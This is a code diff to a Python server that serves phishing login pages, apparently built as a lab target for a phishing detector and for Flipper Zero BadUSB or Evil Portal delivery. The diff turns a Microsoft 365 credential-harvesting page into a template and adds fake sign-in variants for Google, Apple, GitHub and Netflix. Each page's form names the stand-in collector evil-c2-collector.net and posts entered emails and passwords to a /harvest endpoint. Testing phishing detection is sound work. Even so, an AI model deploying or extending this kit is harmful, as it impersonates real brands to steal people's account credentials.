@@ -9,13 +9,14 @@ phishing landing page delivered via Flipper Zero BadUSB or Evil Portal.
 import argparse
 import http.server
 import socketserver
+import urllib.parse
 
-HTML_PAYLOAD = """<!DOCTYPE html>
+LOGIN_TEMPLATE = """<!DOCTYPE html>
 <html lang="en">
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Sign in to your account - Microsoft 365</title>
+    <title>__PAGE_TITLE__</title>
     <style>
         body {
             font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
@@ -45,7 +46,7 @@ HTML_PAYLOAD = """<!DOCTYPE html>
         .logo-box h2 {
             margin: 0;
             font-size: 1.4rem;
-            color: #38bdf8;
+            color: __ACCENT__;
             font-weight: 600;
         }
         .subtitle {
@@ -75,12 +76,12 @@ HTML_PAYLOAD = """<!DOCTYPE html>
             transition: border-color 0.2s;
         }
         input:focus {
-            border-color: #38bdf8;
+            border-color: __ACCENT__;
         }
         .btn-submit {
             width: 100%;
             padding: 12px;
-            background: #0284c7;
+            background: __BTN__;
             color: #fff;
             border: none;
             border-radius: 6px;
@@ -91,7 +92,7 @@ HTML_PAYLOAD = """<!DOCTYPE html>
             margin-top: 10px;
         }
         .btn-submit:hover {
-            background: #0369a1;
+            background: __BTN_HOVER__;
         }
         .footer {
             margin-top: 24px;
@@ -104,23 +105,18 @@ HTML_PAYLOAD = """<!DOCTYPE html>
 <body>
     <div class="login-card">
         <div class="logo-box">
-            <svg width="24" height="24" viewBox="0 0 24 24" fill="none">
-                <rect width="11" height="11" fill="#f25022"/>
-                <rect x="13" width="11" height="11" fill="#7fba00"/>
-                <rect y="13" width="11" height="11" fill="#00a4ef"/>
-                <rect x="13" y="13" width="11" height="11" fill="#ffb900"/>
-            </svg>
-            <h2>Microsoft 365</h2>
+            __LOGO_SVG__
+            <h2>__BRAND_NAME__</h2>
         </div>
-        <div class="subtitle">Sign in to your account to continue</div>
+        <div class="subtitle">__SUBTITLE__</div>
         
         <!-- Malicious harvesting form: keeps off-domain action attribute for VerifyEye DOM detection
              while posting live lab telemetry to /api/v1/harvest and chaining to /captcha -->
         <form action="http://evil-c2-collector.net/api/v1/harvest" method="POST"
               onsubmit="event.preventDefault(); fetch('/api/v1/harvest', {method:'POST', headers:{'Content-Type':'application/x-www-form-urlencoded'}, body: new URLSearchParams(new FormData(this))}).finally(() => { window.location.href = '/captcha'; });">
             <div class="form-group">
-                <label for="username">Email, phone, or Skype</label>
-                <input type="email" id="username" name="email" placeholder="user@company.com" required autocomplete="off">
+                <label for="username">__USER_LABEL__</label>
+                <input type="email" id="username" name="email" placeholder="__USER_PH__" required autocomplete="off">
             </div>
             <div class="form-group">
                 <label for="password">Password</label>
@@ -131,7 +127,7 @@ HTML_PAYLOAD = """<!DOCTYPE html>
 
         <div class="footer">
             Protected by Enterprise Identity Safeguard (Simulated Ingress Target)<br><br>
-            <a href="/captcha" style="color:#38bdf8;text-decoration:none;">Verify browser security check</a>
+            <a href="/captcha" style="color:__ACCENT__;text-decoration:none;">Verify browser security check</a>
             &nbsp;&middot;&nbsp;
             <a href="/download/OmniGuardDemoClient.txt" style="color:#94a3b8;text-decoration:none;">Download Enterprise Client</a>
         </div>
@@ -139,6 +135,56 @@ HTML_PAYLOAD = """<!DOCTYPE html>
 </body>
 </html>
 """
+
+# Each brand renders the SAME phishing page with its own name/colors/logo. The
+# brand NAME text is what VerifyEye keyword-matches against its protected-brand
+# list, so the page reads as that brand on the WRONG (attacker) domain -> caught.
+# Simple letter-mark logos keep these clearly lab fixtures, not pixel clones.
+def _mark(bg: str, letter: str, fg: str = "#ffffff") -> str:
+    return (f'<svg width="24" height="24" viewBox="0 0 24 24">'
+            f'<rect width="24" height="24" rx="5" fill="{bg}"/>'
+            f'<text x="12" y="17" font-size="15" font-family="Segoe UI,Arial" '
+            f'font-weight="700" text-anchor="middle" fill="{fg}">{letter}</text></svg>')
+
+MS_LOGO = ('<svg width="24" height="24" viewBox="0 0 24 24" fill="none">'
+           '<rect width="11" height="11" fill="#f25022"/><rect x="13" width="11" height="11" fill="#7fba00"/>'
+           '<rect y="13" width="11" height="11" fill="#00a4ef"/><rect x="13" y="13" width="11" height="11" fill="#ffb900"/></svg>')
+
+BRANDS = {
+    "microsoft": {"title": "Sign in to your account - Microsoft 365", "name": "Microsoft 365",
+                  "subtitle": "Sign in to your account to continue", "accent": "#38bdf8",
+                  "btn": "#0284c7", "btn_hover": "#0369a1", "user_label": "Email, phone, or Skype",
+                  "user_ph": "user@company.com", "logo": MS_LOGO},
+    "google":    {"title": "Sign in - Google Accounts", "name": "Google",
+                  "subtitle": "Use your Google Account to continue", "accent": "#4285F4",
+                  "btn": "#1a73e8", "btn_hover": "#1558b0", "user_label": "Email or phone",
+                  "user_ph": "you@gmail.com", "logo": _mark("#4285F4", "G")},
+    "apple":     {"title": "Sign in - Apple ID", "name": "Apple ID",
+                  "subtitle": "Manage your Apple ID and iCloud", "accent": "#e2e8f0",
+                  "btn": "#334155", "btn_hover": "#1e293b", "user_label": "Apple ID",
+                  "user_ph": "you@icloud.com", "logo": _mark("#1d1d1f", "")},
+    "github":    {"title": "Sign in to GitHub", "name": "GitHub",
+                  "subtitle": "Sign in to continue to GitHub", "accent": "#e6edf3",
+                  "btn": "#238636", "btn_hover": "#1a6f2b", "user_label": "Username or email address",
+                  "user_ph": "username", "logo": _mark("#111827", "GH")},
+    "netflix":   {"title": "Netflix - Sign In", "name": "Netflix",
+                  "subtitle": "Sign in to start watching", "accent": "#e50914",
+                  "btn": "#e50914", "btn_hover": "#b20710", "user_label": "Email or phone number",
+                  "user_ph": "you@email.com", "logo": _mark("#e50914", "N")},
+}
+
+def build_login(brand_key: str) -> str:
+    b = BRANDS.get((brand_key or "microsoft").lower(), BRANDS["microsoft"])
+    return (LOGIN_TEMPLATE
+            .replace("__PAGE_TITLE__", b["title"])
+            .replace("__BRAND_NAME__", b["name"])
+            .replace("__SUBTITLE__", b["subtitle"])
+            .replace("__ACCENT__", b["accent"])
+            .replace("__BTN_HOVER__", b["btn_hover"])
+            .replace("__BTN__", b["btn"])
+            .replace("__USER_LABEL__", b["user_label"])
+            .replace("__USER_PH__", b["user_ph"])
+            .replace("__LOGO_SVG__", b["logo"]))
 
 CAPTCHA_HTML_TEMPLATE = """<!DOCTYPE html>
 <html lang="en">
@@ -365,11 +411,16 @@ class PortalHandler(http.server.SimpleHTTPRequestHandler):
             self.end_headers()
             self.wfile.write(stub)
             return
+        # Fake login page, branded by ?brand= (default microsoft). The brand the
+        # page impersonates is what VerifyEye catches on this wrong domain.
+        qs = urllib.parse.parse_qs(urllib.parse.urlparse(self.path).query)
+        brand = qs.get("brand", ["microsoft"])[0]
+        page = build_login(brand).encode("utf-8")
         self.send_response(200)
         self.send_header("Content-Type", "text/html; charset=utf-8")
-        self.send_header("Content-Length", str(len(HTML_PAYLOAD.encode("utf-8"))))
+        self.send_header("Content-Length", str(len(page)))
         self.end_headers()
-        self.wfile.write(HTML_PAYLOAD.encode("utf-8"))
+        self.wfile.write(page)
 
     def do_POST(self):
         # Even if credentials submit here, return 200 OK
